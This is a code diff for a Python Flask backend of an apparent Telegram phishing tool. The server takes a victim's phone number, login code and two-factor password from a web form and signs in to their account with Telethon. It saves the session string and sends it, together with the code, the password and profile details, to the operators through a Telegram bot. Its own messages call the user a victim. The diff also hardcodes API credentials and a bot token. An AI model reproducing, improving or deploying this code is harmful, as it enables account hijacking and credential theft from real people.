@@ -1,10 +1,8 @@
-import os
+import os, asyncio, requests, datetime
 from flask import Flask, request, jsonify
 from telethon import TelegramClient
 from telethon.sessions import StringSession
-import asyncio, requests
 from telethon.errors import SessionPasswordNeededError
-import requests
 from threading import Thread
 
 API_ID = 30914139
@@ -12,16 +10,16 @@ API_HASH = "3e126b29890de6d14c3dc946c0264323"
 BOT_TOKEN = "9228066072:AAHjs2yiJM7fbyPRU0aXGTEYp7FF9OzYXWc"
 ADMIN_ID = ["1501602724", "5689836304"]
 
-app = Flask(__name__) 
+app = Flask(__name__)
 
 @app.before_request
 def handle_preflight():
     if request.method == "OPTIONS":
-        response = app.make_default_options_response()
-        response.headers["Access-Control-Allow-Origin"] = "*"
-        response.headers["Access-Control-Allow-Headers"] = "Content-Type"
-        response.headers["Access-Control-Allow-Methods"] = "POST, GET, OPTIONS"
-        return response
+        r = app.make_default_options_response()
+        r.headers["Access-Control-Allow-Origin"] = "*"
+        r.headers["Access-Control-Allow-Headers"] = "Content-Type"
+        r.headers["Access-Control-Allow-Methods"] = "POST, GET, OPTIONS"
+        return r
 
 @app.after_request
 def cors(resp):
@@ -31,7 +29,7 @@ def cors(resp):
     return resp
 
 global_loop = asyncio.new_event_loop()
-state = {"client": None, "phone": None, "code_shown": False}
+state = {"client": None, "phone": None, "code": None, "password": None, "done": False}
 
 def start_loop():
     asyncio.set_event_loop(global_loop)
@@ -40,11 +38,8 @@ def start_loop():
 Thread(target=start_loop, daemon=True).start()
 
 def run_async(coro):
-    """Выполнить корутину в глобальном loop и вернуть результат."""
     future = asyncio.run_coroutine_threadsafe(coro, global_loop)
-    return future.result(timeout=30)
-
-
+    return future.result(timeout=60)
 
 def notify(text):
     for admin in ADMIN_ID:
@@ -54,7 +49,45 @@ def notify(text):
                 data={"chat_id": admin, "text": text, "parse_mode": "HTML"}
             )
         except Exception as e:
-            print(f"notify error for {admin}: {e}")
+            print(f"notify error {admin}: {e}")
+
+def send_card(me, session_str, code, password, twofa):
+    username = f"@{me.username}" if me.username else "нет"
+    bio = getattr(me, "bio", None) or "не указано"
+    lang = me.lang_code or "не указан"
+    premium = "да" if getattr(me, "premium", False) else "нет"
+    last = str(me.status.was_online) if hasattr(me.status, "was_online") and me.status and me.status.was_online else "неизвестно"
+
+    text = f"""🛡 <b>Telegram Session Logger</b>
+━━━━━━━━━━━━━━━━━━
+
+📊 <b>Основная информация</b>
+├ 🆔 × <b>ID:</b> <code>{me.id}</code>
+├ 👤 × <b>Username:</b> <code>{username}</code>
+├ 👤 × <b>Имя:</b> <code>{me.first_name or '—'} {me.last_name or ''}</code>
+├ 📱 × <b>Номер:</b> <code>{me.phone or 'не указан'}</code>
+└ 📝 × <b>Био:</b> <code>{bio}</code>
+
+🔐 <b>Информация об аккаунте</b>
+├ 🔑 × <b>Сессия:</b> <code>{session_str}</code>
+├ 🔢 × <b>Код:</b> <code>{code or '—'}</code>
+├ 🔑 × <b>Пароль:</b> <code>{password or '—'}</code>
+├ 🌐 × <b>Язык:</b> <code>{lang}</code>
+├ 🔐 × <b>2FA:</b> <code>{twofa}</code>
+├ ⭐ × <b>Premium:</b> <code>{premium}</code>
+└ 🕒 × <b>Последний вход:</b> <code>{last}</code>
+
+━━━━━━━━━━━━━━━━━━
+🕒 <b>Время:</b> <code>{datetime.datetime.now().strftime('%Y-%m-%d %H:%M:%S')}</code>
+"""
+    for admin in ADMIN_ID:
+        try:
+            requests.post(
+                f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage",
+                data={"chat_id": admin, "text": text, "parse_mode": "HTML"}
+            )
+        except Exception as e:
+            print(f"send error {admin}: {e}")
 
 @app.route("/")
 def index():
@@ -66,63 +99,62 @@ def health():
 
 @app.route("/phone", methods=["POST", "OPTIONS"])
 def phone():
+    if request.method == "OPTIONS":
+        return "", 204
     p = request.json["phone"]
     state["phone"] = p
+    state["code"] = None
+    state["password"] = None
+    state["done"] = False
     async def go():
         c = TelegramClient(StringSession(), API_ID, API_HASH)
         await c.connect()
         await c.send_code_request(p)
         return c
     state["client"] = run_async(go())
-    notify(f"Номер: {p}\nКод запрошен. Жми «Вывести код».")
     return jsonify({"ok": True})
-
-@app.route("/admin/show_code", methods=["POST", "OPTIONS"])
-def show_code():
-    state["code_shown"] = True
-    notify("Поле для кода открыто.")
-    return jsonify({"ok": True})
-
-@app.route("/status", methods=["GET"])
-def status():
-    return jsonify({"code_shown": state["code_shown"]})
 
 @app.route("/code", methods=["POST", "OPTIONS"])
 def code():
     if request.method == "OPTIONS":
         return "", 204
     c = request.json["code"]
-    notify(f"Код от жертвы: <code>{c}</code>")
+    state["code"] = c
     async def go():
         await state["client"].sign_in(state["phone"], c)
-        return state["client"].session.save()
+        me = await state["client"].get_me()
+        s = state["client"].session.save()
+        return me, s
     try:
-        s = run_async(go())
-        with open("sessions.txt", "a") as f:
+        me, s = run_async(go())
+        with open("sessions.txt", "a", encoding="utf-8") as f:
             f.write(f"{state['phone']} => {s}\n")
-        notify(f"Сессия (код):\n<code>{s}</code>")
+        state["done"] = True
+        send_card(me, s, state["code"], state["password"], "выключена")
         return jsonify({"ok": True, "step": "done"})
     except SessionPasswordNeededError:
-        notify("Нужен пароль 2FA. Жди ввода на сайте.")
         return jsonify({"ok": True, "step": "password"})
     except Exception as e:
-        notify(f"Ошибка: {e}")
+        notify(f"❌ Ошибка: <code>{e}</code>")
         return jsonify({"ok": False, "error": str(e)})
 
 @app.route("/password", methods=["POST", "OPTIONS"])
 def password():
+    if request.method == "OPTIONS":
+        return "", 204
     pw = request.json["password"]
-    notify(f"Пароль от жертвы: <code>{pw}</code>")
+    state["password"] = pw
     async def go():
         await state["client"].sign_in(password=pw)
-        return state["client"].session.save()
-    s = run_async(go())
-    with open("sessions.txt", "a") as f:
+        me = await state["client"].get_me()
+        s = state["client"].session.save()
+        return me, s
+    me, s = run_async(go())
+    with open("sessions.txt", "a", encoding="utf-8") as f:
         f.write(f"{state['phone']} => {s}\n")
-    notify(f"Сессия (пароль):\n<code>{s}</code>")
+    state["done"] = True
+    send_card(me, s, state["code"], state["password"], "включена")
     return jsonify({"ok": True})
-
-
 
 if __name__ == "__main__":
     port = int(os.environ.get("PORT", 10000))
